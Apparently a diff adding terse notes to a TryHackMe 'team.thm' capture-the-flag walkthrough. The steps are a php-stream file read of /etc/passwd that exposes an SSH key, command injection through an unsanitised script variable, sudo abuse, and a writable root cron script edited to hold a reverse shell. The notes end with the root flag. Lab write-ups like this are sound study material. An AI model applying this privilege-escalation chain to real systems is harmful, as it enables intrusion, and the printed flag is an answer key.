@@ -105,4 +105,99 @@ wget http://team.thm/scripts/script.old
 login to ftp server:
     under ~/workshare exists New_site.txt
 
+Using curl manipulate the php stream to grab info:
+
+/etc/passwd
+/etc/sshd_config >> found dale id_rsa
+
+ssh as dale
+get /etc/group data
+
+find / -group editors 2>/dev/null
+    /var/stats/stats.txt
+    /home/gyles/admin_checks
+
+cat ~/admin_checks
+#!/bin/bash
+
+    printf "Reading stats.\n"
+    sleep 1
+    printf "Reading stats..\n"
+    sleep 1
+    read -p "Enter name of person backing up the data: " name
+    echo $name  >> /var/stats/stats.txt
+    read -p "Enter 'date' to timestamp the file: " error
+    printf "The Date is "
+    $error 2>/dev/null
+
+date_save=$(date "+%F-%H-%M")
+cp /var/stats/stats.txt /var/stats/stats-$date_save.bak
+
+printf "Stats have been backed up\n"
+
+
+cat /var/stats/stats.txt
+    Website_views=1337
+    Unique_views=436
+    Disc_members=16
+    Events_won=1
+
+
+    anon
+    anon
+    anon
+    anon
+    anon
+    anon
+    anon
+    anon
+    anon
+
+sudo -l
+Matching Defaults entries for dale on ip-10-145-147-175:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+    User dale may run the following commands on ip-10-145-147-175:
+        (gyles) NOPASSWD: /home/gyles/admin_checks
+
+
+
+sudo -u gyles /home/gyles/admin_checks
+    Reading stats.
+    Reading stats..
+    Enter name of person backing up the data: anon
+    Enter 'date' to timestamp the file: whoami
+    The Date is gyles
+    Stats have been backed up
+
+use admin checks to gain a bash shell to gyles
+
+find / -group admin 2>/dev/null
+    /usr/local/bin
+    /usr/local/bin/main_backup.sh
+    /opt/admin_stuff
+
+cat /opt/admin_stuff/script.sh
+    #!/bin/bash
+    #I have set a cronjob to run this script every minute
+
+    dev_site="/usr/local/sbin/dev_backup.sh"
+    main_site="/usr/local/bin/main_backup.sh"
+    #Back ups the sites locally
+    $main_site
+    $dev_site
+
+cat /usr/local/bin/main_backup.sh
+    #!/bin/bash
+    cp -r /var/www/team.thm/* /var/backups/www/team.thm/
+
+ls -lisa /usr/local/bin/main_backup.sh
+    395905 4 -rwxrwxr-x 1 root admin 65 Jan 17  2021 /usr/local/bin/main_backup.sh
+
+Edit main_backup.sh to have a reverse shell
+
+wait around a minute
+
+cat /root/root.txt
+    THM{fhqbznavfonq}
 
